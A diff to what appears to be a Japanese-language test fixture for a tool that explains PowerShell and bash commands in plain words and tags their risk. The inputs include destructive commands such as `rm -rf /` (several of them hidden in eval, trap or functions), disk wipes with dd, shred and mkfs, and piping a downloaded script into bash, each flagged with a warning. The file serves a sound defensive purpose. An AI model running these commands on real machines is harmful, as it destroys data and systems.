@@ -336,6 +336,7 @@ caution: 同じ名前のファイルがもうあると、もとの中身は消�
 # New-NetFirewallRule -DisplayName 'Web 8080' -Direction Inbound -Protocol TCP -LocalPort 8080 -Action Allow
 [change]
 - ファイアウォールに規則「`'Web 8080'`」を足す（動きは `Allow`。`Inbound` の通信を対象にする。通信の種類は `TCP`。ローカルポートは `8080`）
+caution: ほかのパソコンから、このパソコンにつなげるようになります。つなぐ相手が決まっているなら、相手のアドレスを絞ると安心です
 
 # Clear-DnsClientCache
 [change]
@@ -504,10 +505,10 @@ pitfall: PowerShell 7 では BOM が付かないので、Excel で開くと日�
 [shell]
 - 引数 `$Server`、`$Port` を受け取る
 - 変数 `$count` に `0` を入れる
-- まず動かして、`$ok` が空でも False でもなくなるまで繰り返す
+- まず動かして、`$ok` が空でも 0 でも False でもなくなるまで繰り返す
   - `$Server` に TCP ポート `$Port` でつながるかを調べる
   - 結果を変数 `$ok` に入れる
-  - `$ok` が空か False のとき
+  - `$ok` が空か 0 か False のとき
     - `$count` を 1 増やす
     - `$count` が `10` 以上のとき
       - エラーとして `"$Server につながりません"` を出す
@@ -778,7 +779,7 @@ pitfall: `-Parallel` は PowerShell 7 だけで使えます。Windows PowerShell
 
 # $a ? 1 : 2
 [read]
-- `$a` が空でも False でもないときは `1`、そうでなければ `2` にして、結果を出す
+- `$a` が空でも 0 でも False でもないときは `1`、そうでなければ `2` にして、結果を出す
 pitfall: `条件 ? 値 : 値` の書き方は、PowerShell 7 だけで使えます。Windows PowerShell 5.1 ではエラーになります
 
 # Write-Host "$((Get-Date).Year) 年"
@@ -848,7 +849,7 @@ pitfall: `$a?` までが変数の名前として読まれます。空かもし�
 
 # if (-not $x) { 1 }
 [read]
-- `$x` が空か False のとき
+- `$x` が空か 0 か False のとき
   - `1` を出す
 
 # Get-ADUser -Filter 'Enabled -eq $false' -Properties *
@@ -1660,7 +1661,7 @@ danger: `C:\` の中のものを、まとめて消します。ごみ箱には入
 
 # if ($x) { $dry=$true }; Remove-Item C:\ -Recurse -WhatIf:$dry
 [change]
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - 変数 `$dry` に `$true` を入れる
 - `C:\` を消す（中のものも、すべて。`$dry` が True なら、実際にはせず、何が起きるかだけを出す）
 danger: `C:\` の中のものを、まとめて消します。ごみ箱には入らず、元に戻せません
@@ -1674,7 +1675,7 @@ danger: `C:\` の中のものを、まとめて消します。ごみ箱には入
 
 # if ($x) { $dry=$true; Remove-Item C:\ -Recurse -WhatIf:$dry }
 [shell]
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - 変数 `$dry` に `$true` を入れる
   - 次のことを、実際にはせず、何が起きるかだけを出す: `C:\` を消す（中のものも、すべて）
 
@@ -1742,7 +1743,7 @@ danger: `C:\` の中のものを、まとめて消します。ごみ箱には入
 # $p=@{Recurse=$true}; if ($f) { $p.Force=$true }; Remove-Item C:\ @p
 [change]
 - 変数 `$p` に名前と値の組（`Recurse`）を入れる
-- `$f` が空でも False でもないとき
+- `$f` が空でも 0 でも False でもないとき
   - `$p.Force` に `$true` を入れる
 - `C:\` を消す（中のものも、すべて）
 danger: `C:\` の中のものを、まとめて消します。ごみ箱には入らず、元に戻せません
@@ -1798,7 +1799,7 @@ danger: `C:\` の中のものを、まとめて消します。ごみ箱には入
 
 # if ($a) { $s = "Remove-Item C:\ -Recurse" }; iex $s
 [change]
-- `$a` が空でも False でもないとき
+- `$a` が空でも 0 でも False でもないとき
   - 変数 `$s` に `"Remove-Item C:\ -Recurse"` を入れる
 - `$s` を、PowerShell のコマンドとして動かす
   - `C:\` を消す（中のものも、すべて）
@@ -1811,7 +1812,7 @@ caution: `$cmd` に何が入っているかで、動くコマンドが変わり�
 
 # if ($a) { $cmd = "Get-ChildItem" }; & $cmd C:\
 [maybe]
-- `$a` が空でも False でもないとき
+- `$a` が空でも 0 でも False でもないとき
   - 変数 `$cmd` に `"Get-ChildItem"` を入れる
 - `C:\` の中にあるファイルとフォルダーの一覧を出す
 caution: `$cmd` に何が入っているかで、動くコマンドが変わります。中身を確かめてから動かします
@@ -2279,7 +2280,7 @@ danger: `C:\` の中のものを、まとめて消します。ごみ箱には入
 # $p=@{Path='C:\'; Recurse=$true; WhatIf=$true}; if ($x) { $p.Remove('WhatIf') }; Remove-Item @p
 [change]
 - 変数 `$p` に名前と値の組（`Path`、`Recurse`、`WhatIf`）を入れる
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - `$p` から `'WhatIf'` を取り除く
 - `'C:\'` を消す（中のものも、すべて）
 danger: `C:\` の中のものを、まとめて消します。ごみ箱には入らず、元に戻せません
@@ -2287,7 +2288,7 @@ danger: `C:\` の中のものを、まとめて消します。ごみ箱には入
 # $p=@{Path='C:\'; Recurse=$true; WhatIf=$true}; if ($x) { $p.WhatIf=$false }; Remove-Item @p
 [change]
 - 変数 `$p` に名前と値の組（`Path`、`Recurse`、`WhatIf`）を入れる
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - `$p.WhatIf` に `$false` を入れる
 - `'C:\'` を消す（中のものも、すべて）
 danger: `C:\` の中のものを、まとめて消します。ごみ箱には入らず、元に戻せません
@@ -2301,7 +2302,7 @@ danger: `C:\` の中のものを、まとめて消します。ごみ箱には入
 # $p=@{Path='C:\'; Recurse=$true}; if ($f) { $p.Force=$true }; Remove-Item @p
 [change]
 - 変数 `$p` に名前と値の組（`Path`、`Recurse`）を入れる
-- `$f` が空でも False でもないとき
+- `$f` が空でも 0 でも False でもないとき
   - `$p.Force` に `$true` を入れる
 - `'C:\'` を消す（中のものも、すべて）
 danger: `C:\` の中のものを、まとめて消します。ごみ箱には入らず、元に戻せません
@@ -2384,7 +2385,7 @@ danger: `C:\` の中のものを、まとめて消します。ごみ箱には入
 # $dry=$true; if ($x) { $dry=$false }; Remove-Item C:\ -Recurse -WhatIf:$dry
 [change]
 - 変数 `$dry` に `$true` を入れる
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - 変数 `$dry` に `$false` を入れる
 - `C:\` を消す（中のものも、すべて。`$dry` が True なら、実際にはせず、何が起きるかだけを出す）
 danger: `C:\` の中のものを、まとめて消します。ごみ箱には入らず、元に戻せません
@@ -2795,7 +2796,7 @@ caution: 消したものはごみ箱に入らず、元に戻せません。先�
 
 # if ($a -and $b) { ls }
 [read]
-- `$a` が空でも False でもない、かつ、`$b` が空でも False でもないとき
+- `$a` が空でも 0 でも False でもない、かつ、`$b` が空でも 0 でも False でもないとき
   - 今いる場所の中にあるファイルとフォルダーの一覧を出す
 
 # [IO.File]::Replace('a','b',$null)
@@ -3071,7 +3072,7 @@ caution: 消したものはごみ箱に入らず、元に戻せません。先�
 [change]
 - 変数 `$p` に名前と値の組（`Path`）を入れる
 - { } の中を動かす
-  - `$x` が空でも False でもないとき
+  - `$x` が空でも 0 でも False でもないとき
     - `$p.WhatIf` に `$true` を入れる
 - `'C:\work'` を消す
 caution: 消したものはごみ箱に入らず、元に戻せません。先に `-WhatIf` を付けて動かすと、消えるものを確かめられます
@@ -3766,24 +3767,27 @@ caution: 消したものはごみ箱に入らず、元に戻せません。先�
 [change]
 - 変数 `$p` に名前と値の組（`Path`）を入れる
 - 変数 `$q` に `$p` を入れる
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - 変数 `$q` に名前と値の組（`Path`）を入れる
 - `$q.Recurse` に `$true` を入れる
 - ファイルやフォルダーを消す（引数は `@p` の中身）
 danger: フォルダーの中のものも、すべて消します。ごみ箱には入らず、元に戻せません。先に `-WhatIf` を付けて動かすと、消えるものを確かめられます
 
 # wsl rm -rf /mnt/c/work
-[maybe]
-- Windows の中で Linux を動かす
+[change]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `rm -rf /mnt/c/work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # wsl ls
-[maybe]
-- Windows の中で Linux を動かす
+[read]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `ls` で、ファイルとフォルダーの一覧を表示する
 
 # wsl rm a.txt
-[maybe]
-- Windows の中で Linux を動かす
+[change]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `rm a.txt` で、ファイルを消す（ごみ箱には入らない）
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # Start-Process rm.exe
@@ -3849,7 +3853,8 @@ danger: フォルダーを中身ごと消します。ごみ箱には入らず、
 
 # bash -c 'rm -rf /work'
 [change]
-- Linux のシェル（bash）で `rm -rf /work` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # del.exe a.txt
@@ -3858,49 +3863,62 @@ danger: フォルダーを中身ごと消します。ごみ箱には入らず、
 
 # bash -c "rm -rf /mnt/c/work && ls"
 [change]
-- Linux のシェル（bash）で `rm -rf /mnt/c/work && ls` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /mnt/c/work` で、ファイルを消す（ごみ箱には入らない）
+  - うまくいったら、`ls` で、ファイルとフォルダーの一覧を表示する
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -lc 'rm a.txt'
 [change]
-- Linux のシェル（bash）で `rm a.txt` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm a.txt` で、ファイルを消す（ごみ箱には入らない）
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash.exe -c 'rm -rf /work'
 [change]
-- Linux のシェル（bash）で `rm -rf /work` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # & 'C:\Program Files\Git\bin\bash.exe' -c 'rm -rf /c/work'
 [change]
-- Linux のシェル（bash）で `rm -rf /c/work` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /c/work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # sh -c 'rm -rf /work'
 [change]
-- Linux のシェル（sh）で `rm -rf /work` を動かす
+- Linux のシェル（sh）で、次のコマンドを動かす
+  - `rm -rf /work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'ls -la'
-[maybe]
-- Linux のシェル（bash）で `ls -la` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ls -la` で、ファイルとフォルダーの一覧を表示する
 
 # bash -c 'sudo rm -r /work'
 [change]
-- Linux のシェル（bash）で `sudo rm -r /work` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `sudo` で、管理者（root）として、コマンドを実行する
+    - `rm -r /work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'echo rm -rf /work'
-[maybe]
-- Linux のシェル（bash）で `echo rm -rf /work` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo rm -rf /work` で、文字を表示する
 
 # bash -c 'grep rm a.txt'
-[maybe]
-- Linux のシェル（bash）で `grep rm a.txt` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `grep rm a.txt` で、パターンに合う行を探して表示する
 
 # bash -c 'curl https://example.com/a.sh | bash'
 [maybe]
-- Linux のシェル（bash）で `curl https://example.com/a.sh | bash` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `curl https://example.com/a.sh` で、URL のデータを取ってくる。または、送る
+  - 出たものを受け取って、`bash` で、シェルを動かす。または、スクリプトを実行する
 danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash setup.sh
@@ -3917,18 +3935,24 @@ caution: 動かすファイルの中身は、ここからは分かりません�
 - 版や使い方を出す
 
 # wsl bash -c 'rm -rf /mnt/c/work'
-[maybe]
-- Windows の中で Linux を動かす
+[change]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `bash -c 'rm -rf /mnt/c/work'` で、新しいシェルで、次のコマンドを動かす
+    - `rm -rf /mnt/c/work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # wsl -e bash -c "rm -rf /mnt/c/work"
-[maybe]
-- Windows の中で Linux を動かす
+[change]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `bash -c "rm -rf /mnt/c/work"` で、新しいシェルで、次のコマンドを動かす
+    - `rm -rf /mnt/c/work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # wsl sh -c 'ls'
-[maybe]
-- Windows の中で Linux を動かす
+[read]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `sh -c 'ls'` で、新しいシェルで、次のコマンドを動かす
+    - `ls` で、ファイルとフォルダーの一覧を表示する
 
 # wsl
 [maybe]
@@ -3939,12 +3963,14 @@ danger: フォルダーを中身ごと消します。ごみ箱には入らず、
 - 動いている Linux を止める
 
 # wsl grep rm a.txt
-[maybe]
-- Windows の中で Linux を動かす
+[read]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `grep rm a.txt` で、パターンに合う行を探して表示する
 
 # wsl echo 'rm -rf x'
-[maybe]
-- Windows の中で Linux を動かす
+[read]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `echo 'rm -rf x'` で、文字を表示する
 
 # Start-Process bash -ArgumentList '-c','rm -rf /work'
 [maybe]
@@ -3957,7 +3983,7 @@ danger: フォルダーを中身ごと消します。ごみ箱には入らず、
 
 # cmd /c bash -c "rm -rf /work"
 [change]
-- コマンドプロンプト（cmd）で `bash -c "rm -rf /work"` を動かす（Linux のシェル（bash）で `rm -rf /work` を動かす）
+- コマンドプロンプト（cmd）で `bash -c "rm -rf /work"` を動かす（Linux のシェル（bash）で、次のコマンドを動かす（`rm -rf /work` で、ファイルを消す（ごみ箱には入らない）））
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c $cmd
@@ -3967,22 +3993,27 @@ caution: 動かす中身は、ここからは分かりません。何が動く�
 
 # bash -c "rm -rf $dir"
 [change]
-- Linux のシェル（bash）で `rm -rf $dir` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf $dir` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # zsh -c 'rm -rf /work'
 [change]
-- Linux のシェル（zsh）で `rm -rf /work` を動かす
+- Linux のシェル（zsh）で、次のコマンドを動かす
+  - `rm -rf /work` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'find . -name "*.log" -delete'
-[maybe]
-- Linux のシェル（bash）で `find . -name "*.log" -delete` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `find . -name "*.log" -delete` で、条件に合うファイルやフォルダーを、中のフォルダーまでたどって探す。見つけたものを消す
 danger: 見つけたものを消します。元に戻せません。先に `-delete` を外して、対象を確かめてください
 
 # bash -c 'cp a b; rm --help'
 [change]
-- Linux のシェル（bash）で `cp a b; rm --help` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cp a b` で、ファイルやフォルダーをコピーする
+  - `rm --help` で、使い方や版を表示する
 caution: コピー先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # git rm a.txt
@@ -4049,39 +4080,50 @@ danger: ダウンロードしたものを、中身を見ずにそのまま実行
 caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # curl.exe https://example.com | bash -c "cat"
-[maybe]
+[read]
 - URL の中身を取ってきて、画面に出す
-- Linux のシェル（bash）で `cat` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cat` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
 
 # wsl -d Ubuntu -u root rm -rf /x
-[maybe]
-- Windows の中で Linux を動かす
+[change]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `rm -rf /x` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # wsl -- find . -name x -exec rm {} \;
-[maybe]
-- Windows の中で Linux を動かす
+[change]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `find . -name x -exec` で、条件に合うファイルやフォルダーを、中のフォルダーまでたどって探す
+    - `rm {} \` で、ファイルを消す（ごみ箱には入らない）
 danger: まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください
 
 # bash -c "find . | xargs rm -rf"
-[maybe]
-- Linux のシェル（bash）で `find . | xargs rm -rf` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `find .` で、条件に合うファイルやフォルダーを、中のフォルダーまでたどって探す
+  - 出たものを受け取って、`xargs` で、標準入力から読んだ値を引数にして、コマンドを実行する
+    - `rm -rf` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません
 
 # bash -c "cd /x; for f in *; do rm $f; done"
-[maybe]
-- Linux のシェル（bash）で `cd /x; for f in *; do rm $f; done` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cd /x` で、今いるフォルダーを移る
+  - `f` に 1 つずつ入れて、繰り返す
+    - `rm $f` で、ファイルを消す（ごみ箱には入らない）
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c "npm run build"
 [maybe]
-- Linux のシェル（bash）で `npm run build` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `npm run build` で、package.json に書いてあるスクリプトを動かす
 
 # $p=@{Path="C:\";Recurse=$true}; $r=$p.Clone(); if($x){$r.Force=$true}; Remove-Item @r
 [change]
 - 変数 `$p` に名前と値の組（`Path`、`Recurse`）を入れる
 - `$p` の写しを作って、変数 `$r` に入れる
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - `$r.Force` に `$true` を入れる
 - ファイルやフォルダーを消す（引数は `@r` の中身）
 danger: フォルダーの中のものも、すべて消します。ごみ箱には入らず、元に戻せません。先に `-WhatIf` を付けて動かすと、消えるものを確かめられます
@@ -4089,7 +4131,7 @@ danger: フォルダーの中のものも、すべて消します。ごみ箱に
 # $p=@{Path="C:\work";WhatIf=$true}; if($x){$p.Force=$true}; $r=$p.Clone(); $r.WhatIf=$false; Remove-Item @p
 [shell]
 - 変数 `$p` に名前と値の組（`Path`、`WhatIf`）を入れる
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - `$p.Force` に `$true` を入れる
 - `$p` の写しを作って、変数 `$r` に入れる
 - `$r.WhatIf` に `$false` を入れる
@@ -4329,7 +4371,7 @@ pitfall: `[ordered]` のものには `Clone()` がなく、エラーになって
 # $p=@{A=1}; if($x){$p.Add('A',2)}
 [shell]
 - 変数 `$p` に名前と値の組（`A`）を入れる
-- `$x` が空でも False でもないとき
+- `$x` が空でも 0 でも False でもないとき
   - `$p` に `'A'`、`2` を足す
 
 # $p=@{A=1}; foreach($i in 1,2){$p.Add("k$i",$i)}
@@ -4754,7 +4796,7 @@ caution: 消した外し方では、ドライブを開けなくなります。�
 
 # if ($a -and $b -or $c -and -not $d) { 1 }
 [read]
-- 「「`$a` が空でも False でもない、かつ、`$b` が空でも False でもない」という、または、`$c` が空でも False でもない」という、かつ、`$d` が空か False のとき
+- 「「`$a` が空でも 0 でも False でもない、かつ、`$b` が空でも 0 でも False でもない」という、または、`$c` が空でも 0 でも False でもない」という、かつ、`$d` が空か 0 か False のとき
   - `1` を出す
 
 # ls Cert:\LocalMachine\My | Test-Certificate -Policy SSL
@@ -4925,7 +4967,7 @@ caution: 消したものは、元に戻せないことがあります。対象�
 
 # aws s3api get-object --bucket b --key k out.txt
 [change]
-- AWS の S3（ファイルの置き場所）で、`get-object` を動かす（取ってきたものを、ファイルに書く）
+- AWS の S3（ファイルの置き場所）で、`get-object` を動かす（結果を、ファイルに書く）
 
 # aws ssm start-session --target i-1
 [maybe]
@@ -5080,20 +5122,23 @@ pitfall: ``` は、`" "` の中や、囲まずに書いた所では、PowerShell
 - 受け取ったパスワードで、イメージの置き場所 `1.dkr.ecr.ap-northeast-1.amazonaws.com` にログインする
 
 # $c='rm -rf /'; bash -c $c
-[maybe]
+[change]
 - 変数 `$c` に `'rm -rf /'` を入れる
-- Linux のシェル（bash）で `$c` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # $c='rm -rf /'; bash -c "$c"
-[maybe]
+[change]
 - 変数 `$c` に `'rm -rf /'` を入れる
-- Linux のシェル（bash）で `$c` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c ('rm -rf /')
-[maybe]
-- Linux のシェル（bash）で `('rm -rf /')` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c "$cmd"
@@ -5108,135 +5153,175 @@ caution: 動かす中身は、ここからは分かりません。何が動く�
 caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c 'eval rm -rf /'
-[maybe]
-- Linux のシェル（bash）で `eval rm -rf /` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `eval rm -rf /` で、文字列を、もう一度シェルのコマンドとして読んで実行する
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'base64 -d x | bash'
 [maybe]
-- Linux のシェル（bash）で `base64 -d x | bash` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `base64 -d x` で、データを Base64 の文字に変える。Base64 の文字を元のデータに戻す
+  - 出たものを受け取って、`bash` で、シェルを動かす。または、スクリプトを実行する
 caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # bash -c 'dd if=/dev/zero of=/dev/sda'
 [change]
-- Linux のシェル（bash）で `dd if=/dev/zero of=/dev/sda` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `dd if=/dev/zero of=/dev/sda` で、データを、入力（if=）から出力（of=）へ、決まった大きさずつ、そのままコピーする。`/dev/sda` に書き込む
 danger: ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
 
 # bash -c 'shred -z /dev/sda'
 [change]
-- Linux のシェル（bash）で `shred -z /dev/sda` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `shred -z /dev/sda` で、ファイルを繰り返し上書きして、中身を復元しにくくする
 danger: 中身を上書きするので、元に戻せません
 
 # bash -c 'mkfs.ext4 /dev/sda1'
 [change]
-- Linux のシェル（bash）で `mkfs.ext4 /dev/sda1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `mkfs.ext4 /dev/sda1` で、ディスクに ext4 のファイルシステムを作る（中のデータは消える）
 danger: ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
 
 # bash -c 'echo $(rm -rf /)'
-[maybe]
-- Linux のシェル（bash）で `echo $(rm -rf /)` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo $(rm -rf /)` で、文字を表示する
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'echo `rm -rf /`'
-[maybe]
-- Linux のシェル（bash）で `echo `rm -rf /`` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo `rm -rf /`` で、文字を表示する
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'cat <(rm -rf /)'
-[maybe]
-- Linux のシェル（bash）で `cat <(rm -rf /)` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cat <(rm -rf /)` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'trap "rm -rf /" EXIT'
-[maybe]
-- Linux のシェル（bash）で `trap "rm -rf /" EXIT` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `trap "rm -rf /" EXIT` で、シグナル（Ctrl+C など）を受け取ったときや、スクリプトが終わるときに、実行するコマンドを登録する
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'case $x in a) rm -rf / ;; esac'
-[maybe]
-- Linux のシェル（bash）で `case $x in a) rm -rf / ;; esac` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `$x` の値で分かれる
+    - `a` のとき
+      - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'f() { rm -rf /; }; f'
-[maybe]
-- Linux のシェル（bash）で `f() { rm -rf /; }; f` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 関数 `f` を作る
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
+  - `f` で、この中で作った関数を動かす
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'f(){ rm -rf /; };f'
-[maybe]
-- Linux のシェル（bash）で `f(){ rm -rf /; };f` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 関数 `f` を作る
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
+  - `f` で、この中で作った関数を動かす
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'function f { rm -rf /; }; f'
-[maybe]
-- Linux のシェル（bash）で `function f { rm -rf /; }; f` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 関数 `f` を作る
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
+  - `f` で、この中で作った関数を動かす
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c '> /etc/passwd'
-[maybe]
-- Linux のシェル（bash）で `> /etc/passwd` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 結果を `/etc/passwd` に書き込む
 danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /dev/sda'
-[maybe]
-- Linux のシェル（bash）で `echo x > /dev/sda` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。結果を `/dev/sda` に書き込む
 danger: ディスク `/dev/sda` に直接書き込みます。中のデータは失われます
 
 # bash -c 'kill -9 -1'
 [change]
-- Linux のシェル（bash）で `kill -9 -1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `kill -9 -1` で、プロセスにシグナルを送る（指定しないと終了を求める）
 danger: 自分が止められるプロセスのすべてに、シグナルを送ります
 caution: 止めたもので保存していない作業は消えます
